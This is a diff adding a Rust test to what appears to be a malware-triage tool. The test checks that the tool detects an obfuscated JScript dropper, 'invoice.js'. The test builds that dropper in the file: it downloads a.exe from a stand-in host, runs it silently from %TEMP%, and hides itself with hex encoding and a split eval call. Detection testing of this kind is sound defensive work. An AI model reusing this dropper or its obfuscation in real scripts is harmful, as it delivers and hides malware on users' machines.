@@ -1707,6 +1707,47 @@ fn hidden_script() -> String {
 }
 
 #[test]
+fn what_a_script_does_behind_a_loop_is_found_by_running_it_in_a_machine() {
+    let folder = folder("run_script");
+    // Each character of the code is kept as two hex digits with 7 added. A loop of the
+    // script takes the 7 off again, and the script runs what comes out
+    let code = "var s = new ActiveXObject('WScript.Shell'); \
+        var x = new ActiveXObject('MSXML2.XMLHTTP'); \
+        x.open('GET', 'http://files.example.test/a.exe', false); x.send(); \
+        while (x.readyState < 4) { WScript.Sleep(100); } \
+        s.Run('%TEMP%/a.exe', 0, false);";
+    let hidden: String = code
+        .bytes()
+        .map(|byte| format!("{:02x}", byte + 7))
+        .collect();
+    let script = format!(
+        "var d = \"{hidden}\";\nvar t = \"\";\nfor (var i = 0; i < d.length; i += 2) {{\n  t += String.fromCharCode(parseInt(d.substr(i, 2), 16) - 7);\n}}\nthis[\"ev\" + \"al\"](t);\n"
+    );
+    assert!(!script.contains("WScript") && !script.contains("XMLHTTP"));
+
+    let report = report_of(&folder, "invoice.js", script.as_bytes());
+    assert_eq!(report["file_type"], "script");
+    let found = indicators(&report);
+    assert!(found.contains(&"script_runs_program".to_string()));
+    assert!(found.contains(&"script_downloads".to_string()));
+    for indicator in ["script_runs_program", "script_downloads"] {
+        assert!(evidence(&report, indicator)
+            .iter()
+            .all(|evidence| evidence
+                .starts_with("what the script builds and asks for when it is run: ")));
+    }
+    assert_eq!(report["triage"]["severity"], "high");
+
+    // The same script with nothing to run shows none of it
+    let report = report_of(
+        &folder,
+        "plain.js",
+        b"var d = \"41\";\nvar t = \"\";\nfor (var i = 0; i < d.length; i += 2) {\n  t += d.substr(i, 2);\n}\n",
+    );
+    assert!(!indicators(&report).contains(&"script_runs_program".to_string()));
+}
+
+#[test]
 fn what_hides_the_code_of_a_script_is_told_technique_by_technique() {
     let folder = folder("hidden_script");
     let hidden = hidden_script();
